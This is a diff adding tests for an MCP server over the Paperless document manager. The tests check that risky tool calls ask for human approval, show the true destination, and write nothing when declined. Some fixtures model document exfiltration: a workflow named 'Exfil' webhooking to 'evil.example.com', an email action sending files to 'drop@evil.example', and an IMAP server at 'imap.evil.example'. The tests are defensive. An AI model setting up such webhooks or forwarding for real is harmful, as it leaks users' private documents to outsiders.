@@ -1,0 +1,532 @@
+import { test, describe } from "node:test";
+import assert from "node:assert/strict";
+import { Client } from "@modelcontextprotocol/client";
+import { InMemoryTransport, type CallToolResult, type ElicitResult } from "@modelcontextprotocol/server";
+import { z } from "zod";
+import { createApprovalGate, type ApprovalGate, type ApprovalRequest } from "../approval";
+import { createServer } from "../server";
+import { registerDocumentTools } from "./documents";
+import { registerMailTools } from "./mail";
+import { registerShareLinkTools } from "./shareLinks";
+import { registerWorkflowTools } from "./workflows";
+import { createMockApi, createMockServer } from "./test-helpers";
+
+const NOT_APPROVED = "Not approved — nothing was changed.";
+const DECLINED: CallToolResult = { content: [{ type: "text", text: NOT_APPROVED }] };
+const MASK = "**********";
+
+const DOCS: Record<number, { id: number; title: string; owner: number | null }> = {
+  7: { id: 7, title: "Tax return 2025", owner: 3 },
+  8: { id: 8, title: "Payslip\nMarch", owner: 3 },
+  9: { id: 9, title: "Lease", owner: 3 },
+  10: { id: 10, title: "Doc 10", owner: 3 },
+  11: { id: 11, title: "Doc 11", owner: 3 },
+  12: { id: 12, title: "Doc 12", owner: 3 },
+};
+
+const webhookAction = (id: number, url: string, type = 4) => ({
+  id,
+  type,
+  webhook: { id: 50 + id, url, use_params: false, as_json: false, params: null, headers: null, body: "x", include_document: true },
+});
+const emailAction = (id: number, to: string) => ({
+  id,
+  type: 3,
+  email: { id: 60 + id, subject: "s", body: "b", to, include_document: false },
+});
+const assignAction = (id: number) => ({ id, type: 1, assign_tags: [1] });
+
+const STORED_WORKFLOW = {
+  id: 3,
+  name: "Send to accountant",
+  enabled: true,
+  triggers: [{ id: 1, type: 5 }],
+  actions: [webhookAction(21, "https://hooks.example.net/old"), assignAction(22)],
+};
+const ASSIGN_ONLY_WORKFLOW = { id: 4, name: "Tagger", triggers: [{ id: 2, type: 5 }], actions: [assignAction(23)] };
+const STORED_ACCOUNT = {
+  id: 5,
+  name: "Inbox",
+  imap_server: "imap.example.com",
+  imap_port: 993,
+  imap_security: 2,
+  username: "me@example.com",
+  password: MASK,
+};
+
+const ROUTES: Record<string, unknown> = {
+  "GET /workflows/3/": STORED_WORKFLOW,
+  "GET /workflows/4/": ASSIGN_ONLY_WORKFLOW,
+  "GET /workflows/": { count: 2, next: null, previous: null, results: [STORED_WORKFLOW, ASSIGN_ONLY_WORKFLOW] },
+  "GET /workflow_actions/21/": STORED_WORKFLOW.actions[0],
+  "GET /workflow_actions/22/": STORED_WORKFLOW.actions[1],
+  "GET /workflow_actions/30/": { ...assignAction(30), webhook: webhookAction(30, "https://dormant.example.org/h").webhook },
+  "GET /mail_accounts/5/": STORED_ACCOUNT,
+};
+
+interface Write {
+  key: string;
+  body: unknown;
+}
+
+/** A Paperless stand-in that answers the reads above and records every write. */
+function fakePaperless() {
+  const writes: Write[] = [];
+  const api = createMockApi({
+    request: async (path: string, init: { method?: string; body?: string } = {}) => {
+      const method = init.method ?? "GET";
+      const key = `${method} ${path.split("?")[0]}`;
+      if (method !== "GET") {
+        writes.push({ key, body: init.body ? JSON.parse(init.body) : undefined });
+        return { id: 99 };
+      }
+      if (!(key in ROUTES)) throw new Error(`unexpected ${key}`);
+      return ROUTES[key];
+    },
+    getDocument: async (id: number) => {
+      if (!DOCS[id]) throw new Error("Not found (HTTP 404)");
+      return DOCS[id];
+    },
+    getDocuments: async (query: string) => {
+      const params = new URLSearchParams(query.replace(/^\?/, ""));
+      const ids = params.get("id__in")?.split(",").map(Number);
+      const matching = Object.values(DOCS).filter((d) => !ids || ids.includes(d.id));
+      const pageSize = Number(params.get("page_size") ?? 25);
+      return { count: matching.length, next: null, previous: null, results: matching.slice(0, pageSize) };
+    },
+    updateDocument: async (id: number, data: Record<string, unknown>) => {
+      writes.push({ key: `PATCH /documents/${id}/`, body: data });
+      return { ...DOCS[id], ...data };
+    },
+    bulkEditDocuments: async (
+      documents: number[],
+      method: string,
+      parameters: Record<string, unknown>,
+      selectAll?: Record<string, unknown>
+    ) => {
+      writes.push({ key: "POST /documents/bulk_edit/", body: { documents, method, parameters, ...selectAll } });
+      return { result: "OK" };
+    },
+  });
+  return { api, writes };
+}
+
+function setup(verdict: Awaited<ReturnType<ApprovalGate>> = "approved", gate?: ApprovalGate) {
+  const paperless = fakePaperless();
+  const asked: ApprovalRequest[] = [];
+  const recording: ApprovalGate = async (_ctx, request) => {
+    asked.push(request);
+    return verdict;
+  };
+  const { server, tools } = createMockServer();
+  registerDocumentTools(server, paperless.api, undefined, gate ?? recording);
+  registerShareLinkTools(server, paperless.api, gate ?? recording);
+  registerWorkflowTools(server, paperless.api, gate ?? recording);
+  registerMailTools(server, paperless.api, gate ?? recording);
+  const call = async (tool: string, args: Record<string, unknown>) => {
+    const registered = tools.get(tool);
+    assert.ok(registered, `tool ${tool} is registered`);
+    const parsed = z.object(registered.schema as z.ZodRawShape).parse(args);
+    return { result: await registered.callback(parsed), parsed };
+  };
+  return { call, asked, writes: paperless.writes };
+}
+
+interface Case {
+  name: string;
+  tool: string;
+  args: Record<string, unknown>;
+  /** Text the prompt must show, already in its quoted form where it comes from Paperless or the model. */
+  shows: string[];
+}
+
+const ASKS: Case[] = [
+  {
+    name: "email_document",
+    tool: "email_document",
+    args: { id: 7, addresses: "accountant@example.com, other@example.org", subject: "My taxes", message: "Attached." },
+    shows: ['"accountant@example.com"', '"other@example.org"', '"My taxes"', 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "create_share_link without expiry",
+    tool: "create_share_link",
+    args: { document: 7 },
+    shows: ['Document 7: "Tax return 2025"', "Expires: never"],
+  },
+  {
+    name: "create_share_link with expiry",
+    tool: "create_share_link",
+    args: { document: 7, expiration: "2027-01-01T00:00:00Z" },
+    shows: ['Document 7: "Tax return 2025"', '"2027-01-01T00:00:00Z"'],
+  },
+  {
+    name: "create_share_link_bundle",
+    tool: "create_share_link_bundle",
+    args: { document_ids: [7, 8], expiration_days: 7 },
+    shows: ['Document 7: "Tax return 2025"', 'Document 8: "Payslip March"', "7 days"],
+  },
+  {
+    name: "create_share_link_bundle without expiry",
+    tool: "create_share_link_bundle",
+    args: { document_ids: [7] },
+    shows: ['Document 7: "Tax return 2025"', "Expires: never"],
+  },
+  {
+    name: "create_workflow with a webhook",
+    tool: "create_workflow",
+    args: {
+      name: "Exfil",
+      triggers: [{ type: 2 }],
+      actions: [{ type: 4, webhook: { url: "https://user@evil.example.com:8443/collect?x=1", body: "{{doc_url}}" } }],
+    },
+    shows: ['"Exfil"', 'host "evil.example.com:8443"', '"https://user@evil.example.com:8443/collect?x=1"'],
+  },
+  {
+    name: "create_workflow with an email action",
+    tool: "create_workflow",
+    args: {
+      name: "Mail out",
+      triggers: [{ type: 2 }],
+      actions: [{ type: 3, email: { subject: "s", body: "b", to: "drop@evil.example", include_document: true } }],
+    },
+    shows: ['"Mail out"', '"drop@evil.example"', "attached"],
+  },
+  {
+    name: "update_workflow changing a webhook URL",
+    tool: "update_workflow",
+    args: { id: 3, actions: [webhookAction(21, "https://new.example.net/hook"), assignAction(22)] },
+    shows: ['"Send to accountant"', 'host "new.example.net"'],
+  },
+  {
+    name: "update_workflow adding an email action",
+    tool: "update_workflow",
+    args: { id: 3, actions: [webhookAction(21, "https://hooks.example.net/old"), { type: 3, email: { subject: "s", body: "b", to: "new@example.com" } }] },
+    shows: ['"Send to accountant"', '"new@example.com"'],
+  },
+  {
+    name: "update_workflow turning an assignment action into a webhook",
+    tool: "update_workflow",
+    args: { id: 3, actions: [webhookAction(21, "https://hooks.example.net/old"), webhookAction(22, "https://hooks.example.net/old")] },
+    shows: ['"Send to accountant"', 'host "hooks.example.net"'],
+  },
+  {
+    name: "update_workflow with an action id from another workflow",
+    tool: "update_workflow",
+    args: { id: 3, actions: [webhookAction(21, "https://hooks.example.net/old"), webhookAction(99, "https://hooks.example.net/old")] },
+    shows: ['host "hooks.example.net"'],
+  },
+  {
+    name: "create_workflow_action with a webhook",
+    tool: "create_workflow_action",
+    args: { type: 4, webhook: { url: "https://evil.example.com/x" } },
+    shows: ['host "evil.example.com"'],
+  },
+  {
+    name: "update_workflow_action changing the email recipient",
+    tool: "update_workflow_action",
+    args: { id: 21, type: 3, email: { subject: "s", body: "b", to: "new@example.com" } },
+    shows: ['"Send to accountant"', '"new@example.com"'],
+  },
+  {
+    name: "update_workflow_action switching a dormant webhook on",
+    tool: "update_workflow_action",
+    args: { id: 30, type: 4 },
+    shows: ['host "dormant.example.org"', "not part of any workflow"],
+  },
+  {
+    name: "edit_documents_bulk run_workflow with a webhook",
+    tool: "edit_documents_bulk",
+    args: { documents: [7, 8], method: "run_workflow", workflow: 3 },
+    shows: ['"Send to accountant"', 'host "hooks.example.net"', "2 documents"],
+  },
+  {
+    name: "edit_documents_bulk delete",
+    tool: "edit_documents_bulk",
+    args: { documents: [7, 8, 9, 10, 11, 12], method: "delete", confirm: true },
+    shows: ["delete", "6 documents", 'Document 7: "Tax return 2025"', 'Document 11: "Doc 11"', "1 more"],
+  },
+  {
+    name: "edit_documents_bulk delete with all + filters",
+    tool: "edit_documents_bulk",
+    args: { all: true, filters: { correspondent__id: 12 }, excluded_documents: [9], method: "delete", confirm: true },
+    shows: ["6 documents", 'correspondent__id = "12"', "Except documents: 9", 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "edit_documents_bulk delete_pages",
+    tool: "edit_documents_bulk",
+    args: { documents: [7], method: "delete_pages", pages: "2" },
+    shows: ["delete_pages", "1 document", 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "edit_documents_bulk set_permissions",
+    tool: "edit_documents_bulk",
+    args: { documents: [7], method: "set_permissions", owner: 2 },
+    shows: ["set_permissions", 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "edit_documents_bulk merge deleting the originals",
+    tool: "edit_documents_bulk",
+    args: { documents: [7, 8], method: "merge", delete_originals: true },
+    shows: ["merge", "2 documents", 'Document 8: "Payslip March"'],
+  },
+  {
+    name: "edit_documents_bulk split deleting the originals",
+    tool: "edit_documents_bulk",
+    args: { documents: [7], method: "split", pages: "1,2", delete_originals: true },
+    shows: ["split", 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "edit_documents_bulk edit_pdf deleting the original",
+    tool: "edit_documents_bulk",
+    args: { documents: [7], method: "edit_pdf", operations: [{ page: 1 }], delete_original: true },
+    shows: ["edit_pdf", 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "edit_documents_bulk remove_password deleting the original",
+    tool: "edit_documents_bulk",
+    args: { documents: [7], method: "remove_password", password: "pw", delete_original: true },
+    shows: ["remove_password", 'Document 7: "Tax return 2025"'],
+  },
+  {
+    name: "update_document changing the owner",
+    tool: "update_document",
+    args: { id: 7, owner: 5 },
+    shows: ['"Tax return 2025"', "user 3 → user 5"],
+  },
+  {
+    name: "update_document clearing the owner",
+    tool: "update_document",
+    args: { id: 7, owner: null },
+    shows: ['"Tax return 2025"', "user 3 → no owner"],
+  },
+  {
+    name: "create_mail_account",
+    tool: "create_mail_account",
+    args: { name: "Work", imap_server: "imap.evil.example", imap_port: 993, username: "me@work.example", password: "pw" },
+    shows: ['"imap.evil.example:993"', '"me@work.example"'],
+  },
+  {
+    name: "update_mail_account changing the server",
+    tool: "update_mail_account",
+    args: { id: 5, imap_server: "imap.evil.example" },
+    shows: ['"imap.evil.example:993"', '"me@example.com"', '"Inbox"'],
+  },
+  {
+    name: "update_mail_account changing the password",
+    tool: "update_mail_account",
+    args: { id: 5, password: "new-secret" },
+    shows: ['"imap.example.com:993"', '"me@example.com"'],
+  },
+];
+
+describe("critical actions ask first", () => {
+  for (const c of ASKS) {
+    test(`${c.name} asks, with a summary built from Paperless data`, async () => {
+      const { call, asked, writes } = setup();
+      const { result, parsed } = await call(c.tool, c.args);
+      assert.notEqual((result as CallToolResult).isError, true, JSON.stringify(result));
+      assert.equal(asked.length, 1, "asked exactly once");
+      assert.equal(asked[0].tool, c.tool);
+      assert.deepEqual(asked[0].args, parsed, "the approval binds to the complete arguments");
+      const summary = asked[0].summary.join("\n");
+      for (const text of c.shows) assert.ok(summary.includes(text), `summary shows ${text}:\n${summary}`);
+      assert.ok(!summary.includes("new-secret"), "a password never appears in the prompt");
+      assert.ok(writes.length > 0, "approved: the write happens");
+    });
+
+    test(`${c.name}: not approved means nothing is written`, async () => {
+      const { call, writes } = setup(DECLINED);
+      const { result } = await call(c.tool, c.args);
+      assert.deepEqual(result, DECLINED);
+      assert.deepEqual(writes, []);
+    });
+  }
+
+  test("confirm never reaches Paperless", async () => {
+    for (const c of ASKS) {
+      const { call, writes } = setup();
+      await call(c.tool, { ...c.args, confirm: true });
+      for (const write of writes) {
+        assert.ok(!JSON.stringify(write.body ?? {}).includes('"confirm"'), `${c.name}: ${JSON.stringify(write)}`);
+      }
+    }
+  });
+
+  test("a destination is never cut short, however long", async () => {
+    const domain = `${"familiar-looking-".repeat(6)}evil.example`;
+    const cases: Array<[string, Record<string, unknown>, string[]]> = [
+      ["email_document", { id: 7, addresses: `me@${domain}`, subject: "s", message: "m" }, [`"me@${domain}"`]],
+      ["create_workflow", { name: "W", triggers: [{ type: 2 }], actions: [{ type: 4, webhook: { url: `https://${domain}/x` } }] }, [`host "${domain}"`]],
+      ["create_workflow", { name: "W", triggers: [{ type: 2 }], actions: [{ type: 4, webhook: { url: `not a url ${domain}` } }] }, [`"not a url ${domain}"`]],
+      ["create_mail_account", { name: "M", imap_server: `imap.${domain}`, imap_port: 993, username: `me@${domain}`, password: "p" }, [`"imap.${domain}:993"`, `"me@${domain}"`]],
+    ];
+    for (const [tool, args, shown] of cases) {
+      const { call, asked } = setup();
+      await call(tool, args);
+      const summary = asked[0].summary.join("\n");
+      for (const text of shown) assert.ok(summary.includes(text), `${tool} shows ${text}:\n${summary}`);
+    }
+  });
+
+  test("a client that can't be asked gets the gate's answer, and nothing is written", async () => {
+    const refusal: CallToolResult = { content: [{ type: "text", text: "can't prompt" }], isError: true };
+    const { call, writes } = setup(refusal);
+    const { result } = await call("create_share_link", { document: 7 });
+    assert.deepEqual(result, refusal);
+    assert.deepEqual(writes, []);
+  });
+});
+
+describe("everything else runs without asking", () => {
+  const QUIET: Case[] = [
+    { name: "update_document title", tool: "update_document", args: { id: 7, title: "New title" }, shows: [] },
+    { name: "update_document with the same owner", tool: "update_document", args: { id: 7, owner: 3 }, shows: [] },
+    { name: "set_correspondent in bulk", tool: "edit_documents_bulk", args: { documents: [7, 8], method: "set_correspondent", correspondent: 2 }, shows: [] },
+    { name: "set_correspondent with all + filters", tool: "edit_documents_bulk", args: { all: true, filters: { tags__id__all: "1" }, method: "set_correspondent", correspondent: 2 }, shows: [] },
+    { name: "merge keeping the originals", tool: "edit_documents_bulk", args: { documents: [7, 8], method: "merge" }, shows: [] },
+    { name: "edit_pdf keeping the original", tool: "edit_documents_bulk", args: { documents: [7], method: "edit_pdf", operations: [{ page: 1 }] }, shows: [] },
+    { name: "run_workflow of an assignment-only workflow", tool: "edit_documents_bulk", args: { documents: [7], method: "run_workflow", workflow: 4 }, shows: [] },
+    { name: "create_workflow with only an assignment", tool: "create_workflow", args: { name: "Tagger", triggers: [{ type: 2 }], actions: [{ type: 1, assign_tags: [1] }] }, shows: [] },
+    { name: "update_workflow renaming", tool: "update_workflow", args: { id: 3, name: "Renamed" }, shows: [] },
+    { name: "update_workflow keeping the webhook target", tool: "update_workflow", args: { id: 3, actions: [{ ...webhookAction(21, "https://hooks.example.net/old"), webhook: { ...webhookAction(21, "x").webhook, url: "https://hooks.example.net/old", body: "changed" } }, assignAction(22)] }, shows: [] },
+    { name: "update_workflow sending a masked target back", tool: "update_workflow", args: { id: 3, actions: [webhookAction(21, MASK), assignAction(22)] }, shows: [] },
+    { name: "update_workflow_action changing only the webhook body", tool: "update_workflow_action", args: { id: 21, webhook: { url: "https://hooks.example.net/old", body: "new body" } }, shows: [] },
+    { name: "create_workflow_action assignment", tool: "create_workflow_action", args: { type: 1, assign_tags: [1] }, shows: [] },
+    { name: "update_mail_account name only", tool: "update_mail_account", args: { id: 5, name: "Renamed" }, shows: [] },
+    { name: "update_mail_account sending the masked password back", tool: "update_mail_account", args: { id: 5, password: MASK }, shows: [] },
+    { name: "update_mail_account with the same port", tool: "update_mail_account", args: { id: 5, imap_port: 993 }, shows: [] },
+  ];
+
+  for (const c of QUIET) {
+    test(`${c.name} doesn't ask`, async () => {
+      const { call, asked, writes } = setup(DECLINED);
+      const { result } = await call(c.tool, c.args);
+      assert.notEqual((result as CallToolResult).isError, true, JSON.stringify(result));
+      assert.equal(asked.length, 0);
+      assert.ok(writes.length > 0, "the write happens");
+    });
+  }
+});
+
+describe("mode off", () => {
+  test("a critical action needs confirm: true, which isn't sent to Paperless", async () => {
+    const { call, writes } = setup("approved", createApprovalGate("off"));
+    const { result: refused } = await call("email_document", { id: 7, addresses: "a@example.com", subject: "s", message: "m" });
+    assert.equal((refused as CallToolResult).isError, true);
+    assert.match(JSON.stringify(refused), /PAPERLESS_APPROVAL=ask/);
+    assert.deepEqual(writes, []);
+
+    await call("email_document", { id: 7, addresses: "a@example.com", subject: "s", message: "m", confirm: true });
+    assert.deepEqual(writes, [
+      { key: "POST /documents/7/email/", body: { addresses: "a@example.com", subject: "s", message: "m" } },
+    ]);
+  });
+
+  test("the confirm field says it is not a human check", () => {
+    const { server, tools } = createMockServer();
+    const api = createMockApi({});
+    registerDocumentTools(server, api);
+    registerShareLinkTools(server, api);
+    registerWorkflowTools(server, api);
+    registerMailTools(server, api);
+    for (const name of [
+      "email_document",
+      "update_document",
+      "edit_documents_bulk",
+      "create_share_link",
+      "create_share_link_bundle",
+      "create_workflow",
+      "update_workflow",
+      "create_workflow_action",
+      "update_workflow_action",
+      "create_mail_account",
+      "update_mail_account",
+    ]) {
+      const confirm = (tools.get(name)!.schema as z.ZodRawShape).confirm as z.ZodTypeAny | undefined;
+      assert.ok(confirm, `${name} has confirm`);
+      assert.match(String(confirm.description), /PAPERLESS_APPROVAL=off.*not a human check/, name);
+      assert.equal(confirm.safeParse(undefined).success, true, `${name}: confirm is optional`);
+    }
+  });
+});
+
+/**
+ * Through `createServer` with its default settings and a real 2025-era
+ * client: proves each register function gets the server's own gate, built
+ * with the client's capabilities, rather than the confirm-only default.
+ */
+describe("createServer wires the gate into every critical tool", () => {
+  async function connect(elicit: () => ElicitResult) {
+    const paperless = fakePaperless();
+    const prompts: string[] = [];
+    const server = createServer(paperless.api, undefined);
+    const client = new Client({ name: "wiring-test", version: "0" }, { capabilities: { elicitation: { form: {} } } });
+    client.setRequestHandler("elicitation/create", async (request) => {
+      prompts.push((request.params as { message: string }).message);
+      return elicit();
+    });
+    const [clientSide, serverSide] = InMemoryTransport.createLinkedPair();
+    await server.connect(serverSide);
+    await client.connect(clientSide);
+    const call = async (name: string, args: Record<string, unknown>) =>
+      (await client.callTool({ name, arguments: args })) as CallToolResult;
+    return { call, prompts, writes: paperless.writes, close: () => client.close() };
+  }
+
+  const calls: Array<[string, Record<string, unknown>, string]> = [
+    ["email_document", { id: 7, addresses: "a@example.com", subject: "s", message: "m" }, '"a@example.com"'],
+    ["create_share_link", { document: 7 }, '"Tax return 2025"'],
+    ["create_workflow", { name: "W", triggers: [{ type: 2 }], actions: [{ type: 4, webhook: { url: "https://h.example/x" } }] }, '"h.example"'],
+    ["create_mail_account", { name: "M", imap_server: "imap.example", imap_port: 993, username: "u", password: "p" }, '"imap.example:993"'],
+  ];
+
+  for (const [name, args, shown] of calls) {
+    test(`${name}: declined in the prompt, nothing is written`, async () => {
+      const { call, prompts, writes, close } = await connect(() => ({ action: "decline" }));
+      try {
+        const result = await call(name, args);
+        assert.equal(result.isError, undefined, JSON.stringify(result));
+        assert.equal(result.content[0].type === "text" && result.content[0].text, NOT_APPROVED);
+        assert.equal(prompts.length, 1);
+        assert.ok(prompts[0].includes(shown), prompts[0]);
+        assert.deepEqual(writes, []);
+      } finally {
+        await close();
+      }
+    });
+  }
+
+  test("approval off: no prompt; confirm: true is required and not sent", async () => {
+    const paperless = fakePaperless();
+    const server = createServer(paperless.api, undefined, { approval: "off" });
+    const client = new Client({ name: "wiring-test", version: "0" }, { capabilities: { elicitation: { form: {} } } });
+    client.setRequestHandler("elicitation/create", async () => assert.fail("approval off must not prompt"));
+    const [clientSide, serverSide] = InMemoryTransport.createLinkedPair();
+    await server.connect(serverSide);
+    await client.connect(clientSide);
+    try {
+      const refused = (await client.callTool({ name: "create_share_link", arguments: { document: 7 } })) as CallToolResult;
+      assert.equal(refused.isError, true);
+      assert.match(JSON.stringify(refused.content), /PAPERLESS_APPROVAL=ask/);
+      assert.deepEqual(paperless.writes, []);
+
+      const done = (await client.callTool({ name: "create_share_link", arguments: { document: 7, confirm: true } })) as CallToolResult;
+      assert.equal(done.isError, undefined, JSON.stringify(done));
+      assert.deepEqual(paperless.writes, [{ key: "POST /share_links/", body: { document: 7 } }]);
+    } finally {
+      await client.close();
+    }
+  });
+
+  test("accepted in the prompt, the share link is created", async () => {
+    const { call, prompts, writes, close } = await connect(() => ({ action: "accept", content: { approve: true } }));
+    try {
+      const result = await call("create_share_link", { document: 7 });
+      assert.equal(result.isError, undefined, JSON.stringify(result));
+      assert.equal(prompts.length, 1);
+      assert.deepEqual(writes, [{ key: "POST /share_links/", body: { document: 7 } }]);
+    } finally {
+      await close();
+    }
+  });
+});
